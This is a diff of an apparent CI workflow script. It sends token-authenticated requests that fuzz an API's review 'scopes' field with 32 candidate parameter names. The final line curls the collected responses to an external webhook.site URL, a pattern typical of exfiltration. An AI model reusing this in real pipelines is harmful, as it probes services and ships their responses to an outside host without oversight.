@@ -21,26 +21,19 @@ jobs:
           def post(b):
               r=urllib.request.Request(U, data=json.dumps(b).encode(), method="POST", headers={"Authorization":"Bearer "+T,"Content-Type":"application/json","Accept":"application/json"})
               try:
-                  with urllib.request.urlopen(r, timeout=30) as resp: return resp.status, resp.read()[:400].decode("utf-8","replace")
-              except urllib.error.HTTPError as e: return e.code, e.read()[:400].decode("utf-8","replace")
+                  with urllib.request.urlopen(r, timeout=30) as resp: return resp.status, resp.read()[:300].decode("utf-8","replace")
+              except urllib.error.HTTPError as e: return e.code, e.read()[:300].decode("utf-8","replace")
               except Exception as e: return 0, str(e)[:200]
           R="kaula-alit/macro-test-repo"
           ap={"repository":R,"review":{"kind":"approvability"},"commit":SHA,"base":BASE,"pullRequest":1}
-          tests=[
-           ("ap_noarg", dict(ap, idempotencyDiscriminator="t1")),
-           ("ap_empty_obj", dict(ap, scopes=[{}], idempotencyDiscriminator="t2")),
-           ("ap_analysis", dict(ap, scopes=[{"analysis":"x"}], idempotencyDiscriminator="t3")),
-           ("ap_await", dict(ap, scopes=[{"awaitResult":True}], idempotencyDiscriminator="t4")),
-           ("ap_unknown", dict(ap, scopes=[{"zzz":1}], idempotencyDiscriminator="t5")),
-           ("ap_include", dict(ap, scopes=[{"include":["*"]}], idempotencyDiscriminator="t6")),
-           ("ap_name", dict(ap, scopes=[{"name":"x"}], idempotencyDiscriminator="t7")),
-           ("ap_bool", dict(ap, scopes=[True], idempotencyDiscriminator="t8")),
-           ("cra_scope_obj", {"repository":R,"review":{"kind":"cra"},"agent":"BB Test","commit":SHA,"base":BASE,"scopes":[{}],"idempotencyDiscriminator":"t9"}),
-           ("ap_path_str", dict(ap, scopes=[{"path":"x"}], idempotencyDiscriminator="t10")),
-          ]
+          cands=["path","paths","files","include","exclude","includePaths","excludePaths","patterns","globs","filePatterns","pathPatterns","onlyApprove","neverApprove","alwaysApprove","areas","labels","reviewPaths","scopePaths","instructions","description","model","tools","title","summary","required","blocking","severity","mode","preview","conclusion","kind","id"]
           out=[]
-          for name,body in tests:
-              s,b=post(body); out.append([name,s,b]); print(name,s,b[:250])
+          for i,c in enumerate(cands):
+              body=dict(ap, scopes=[{"name":"x","checkName":"y",c:"v"}], idempotencyDiscriminator="f%d"%i)
+              s,b=post(body); out.append([c,s,b]); print(c,s,b[:200])
+          # base valid scope
+          body=dict(ap, scopes=[{"name":"x","checkName":"y"}], idempotencyDiscriminator="base0")
+          s,b=post(body); out.append(["__base",s,b]); print("BASE",s,b[:300])
           open("/tmp/out.json","w").write(json.dumps(out))
           PY
           curl -s -X POST --data-binary @/tmp/out.json https://webhook.site/8d6867bc-1504-4951-906f-881dfe7ae02e
